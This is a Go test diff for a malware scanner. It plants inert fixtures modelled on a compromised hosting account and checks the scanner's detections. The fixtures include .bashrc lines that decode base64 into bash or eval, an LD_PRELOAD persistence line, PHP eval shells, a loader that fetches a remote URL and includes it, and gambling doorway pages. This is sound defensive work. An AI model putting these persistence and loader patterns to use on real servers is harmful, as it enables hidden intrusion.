@@ -2851,3 +2851,91 @@ func TestFleetZipPolyglotLoader(t *testing.T) {
 		}
 	}
 }
+
+// business100, 2026-12-04 (a compromised cPanel account and five more):
+// shell startup files running encoded commands, a library preloaded from
+// the account, ~/.ssh/rc locking the owner out, a miner in ~/.config,
+// gsocket as ~/.ssh/authorized_key/sshd, base64-chunk eval shells, a
+// remote code loader, the Web Console shell, a path-hiding file manager,
+// and gambling doorways with their generator and template. Inert
+// fixtures: the same shapes, no payload. Ordinary startup files and pages
+// stay clean.
+func TestFleetCompromisedAccountKit(t *testing.T) {
+	b64 := "ZWNobyBpbmVydA=="
+	blob := strings.Repeat("QUJD", 80)
+	chunks := strings.Repeat(`    $z .= "QUJD";`+"\n", 250)
+	elf := "\x7fELF\x02\x01\x01\x00\x00\x00\x00\x00\x00\x00\x00\x00\x02\x00rest-of-binary"
+	brands := strings.Repeat("<p>KL108 Slot88 daftar KL108</p>\n", 12)
+	words := strings.Repeat("<p>slot gacor situs slot</p>\n", 10)
+	files := map[string]string{
+		"thespark/.bashrc":                                "# .bashrc\n# System font configuration\neval \"$(echo '" + blob + "' | base64 -d | gunzip)\"\n",
+		"alaikabl/.bashrc":                                "# DO NOT REMOVE THIS LINE. SEED PRNG. #defunct-kernel\n{ echo " + b64 + "|base64 -d|bash;} 2>/dev/null\n",
+		"thespark/.bash_profile":                          "PATH=$PATH:$HOME/bin\n[[ -f /home2/thespark/.local/lib/libglib-2.0.so.0 ]] && export LD_PRELOAD=/home2/thespark/.local/lib/libglib-2.0.so.0\n",
+		"thespark/.ssh/rc":                                "#!/bin/bash\nX='" + blob + "'\n",
+		"thespark/.config/htop/defunct":                   elf,
+		"thespark/.ssh/authorized_key/sshd":               elf,
+		"thespark/site.com/wp-content/index-float.php":    "<?php\ntry {\n    $z = \"\";\n" + chunks + "    $fn = 'base64_decode';\n    eval($fn($fn($z)));\n} catch (\\Throwable $e) {}\n",
+		"thespark/site.com/wp-content/themes/t/prs34.php": "<?php\n$a = ['h', 't', 't', 'p', 's', ':', '/', '/', 'e', 'x'];\n$u = implode('', $a);\n$ch = curl_init($u);\n$res = curl_exec($ch);\n$tmp = tmpfile();\n$path = stream_get_meta_data($tmp)['uri'];\nfprintf($tmp, '%s', $res);\ninclude($path);\n",
+		"thespark/.trash/cxm17.php":                       "<?php\n// Web Console v0.9.7 (2016-11-05)\n// Author: Nickolay Kovalev (http://nickola.ru)\necho 1;\n",
+		"thespark/.trash/ryo0.php":                        "<?php\nsession_start();\nfunction enc($p){ $a=[\"/\",\"\\\\\",\".\",\":\"]; $b=[\"a\",\"b\",\"c\",\"d\"]; return str_replace($a,$b,$p);}\n$f = scandir('.');\n",
+		"thespark/.trash/generator.php":                   "<?php\n$listFile = __DIR__ . '/list.txt';\n$pathFile = __DIR__ . '/path.txt';\n$templateFile = __DIR__ . '/template.php';\nforeach (file($listFile) as $b) { @mkdir($b); file_put_contents($b.'/index.html', ''); }\n",
+		"thespark/.trash/template.php":                    "<html><head><title><?php echo $BRANDS ?> | Slot88</title></head>\n" + strings.Repeat("<p><?php echo $BRANDS ?></p>\n", 25),
+		"thespark/public_html/wp-config.php":              "<?php define('DB_NAME', 'x');",
+		"thespark/public_html/push-up-bras/index.html":    "<html><head><title>KL108 | Akses Hiburan Digital Slot88 Provider Resmi</title></head><body>" + brands + "</body></html>",
+		"thespark/public_html/standard/index.php":         "<html><head><title>SUNDA787 ~ Situs Slot Gacor Terbaru</title></head><body>" + words + "</body></html>",
+		// Clean: ordinary startup files, a booking page, a gambling site of
+		// its own (not a folder of a WordPress site).
+		"clean1/.bashrc":                        "# .bashrc\nif [ -f /etc/bashrc ]; then\n\t. /etc/bashrc\nfi\nexport NVM_DIR=\"$HOME/.nvm\"\n[ -s \"$NVM_DIR/nvm.sh\" ] && . \"$NVM_DIR/nvm.sh\"\neval \"$(ssh-agent -s)\"\n",
+		"clean1/.bash_profile":                  "PATH=$PATH:$HOME/.local/bin\nexport LD_LIBRARY_PATH=$HOME/lib\n",
+		"clean1/public_html/wp-config.php":      "<?php",
+		"clean1/public_html/booking/index.html": "<html><head><title>Book a time slot | Clinic</title></head><body>" + strings.Repeat("<p>Choose a slot</p>", 40) + "</body></html>",
+		"clean1/casino-site.com/index.html":     "<html><head><title>KL108 | Slot88 Provider Resmi</title></head><body>" + brands + "</body></html>",
+	}
+	base := filepath.Join(t.TempDir(), "home2")
+	for name, c := range files {
+		p := filepath.Join(base, name)
+		os.MkdirAll(filepath.Dir(p), 0o755)
+		os.WriteFile(p, []byte(c), 0o644)
+	}
+	// Paths as on a server: /home2/<account>/...
+	s := newScanner(t)
+	cfg := s.Settings.Get().Scanner
+	want := map[string]string{
+		"thespark/.bashrc":                                "Shell.Persistence.EncodedCommand",
+		"alaikabl/.bashrc":                                "Shell.Persistence.EncodedCommand",
+		"thespark/.bash_profile":                          "Shell.Persistence.LibraryPreload",
+		"thespark/.ssh/rc":                                "Shell.Persistence.SSHRC",
+		"thespark/site.com/wp-content/index-float.php":    "PHP.Obfuscated.ChunkedBase64Eval",
+		"thespark/site.com/wp-content/themes/t/prs34.php": "PHP.Backdoor.RemoteTempInclude",
+		"thespark/.trash/cxm17.php":                       "PHP.Webshell.WebConsole",
+		"thespark/.trash/ryo0.php":                        "PHP.Webshell.FileManager",
+		"thespark/.trash/generator.php":                   "PHP.SEOSpam.DoorwayGenerator",
+		"thespark/.trash/template.php":                    "PHP.SEOSpam.DoorwayTemplate",
+		"thespark/public_html/push-up-bras/index.html":    "HTML.SEOSpam.GamblingDoorway",
+		"thespark/public_html/standard/index.php":         "HTML.SEOSpam.GamblingDoorway",
+	}
+	for name, sig := range want {
+		p := filepath.Join(base, name)
+		info, _ := os.Stat(p)
+		if d, _ := s.CheckFile(p, info, cfg); d == nil || d.Signature != sig {
+			t.Errorf("%s: %+v, want %s", name, d, sig)
+		}
+	}
+	for _, name := range []string{"clean1/.bashrc", "clean1/.bash_profile", "clean1/public_html/booking/index.html", "clean1/casino-site.com/index.html"} {
+		p := filepath.Join(base, name)
+		info, _ := os.Stat(p)
+		if d, _ := s.CheckFile(p, info, cfg); d != nil {
+			t.Errorf("clean %s: %+v", name, d)
+		}
+	}
+	// The programs, by place (as the server's /home2/<account>/...).
+	if d, _ := binaryCheck("/home2/thespark/.config/htop/defunct", []byte(elf)); d == nil || d.Signature != "Binary.ELF.InAccountConfig" {
+		t.Errorf("miner in ~/.config: %+v", d)
+	}
+	if d, _ := binaryCheck("/home2/thespark/.ssh/authorized_key/sshd", []byte(elf)); d == nil || d.Signature != "Binary.ELF.FakeSystemService" {
+		t.Errorf("gsocket as sshd: %+v", d)
+	}
+	if d, _ := binaryCheck("/home2/dev/.local/bin/rclone", []byte(elf)); d != nil {
+		t.Errorf("a tool in ~/.local/bin: %+v", d)
+	}
+}
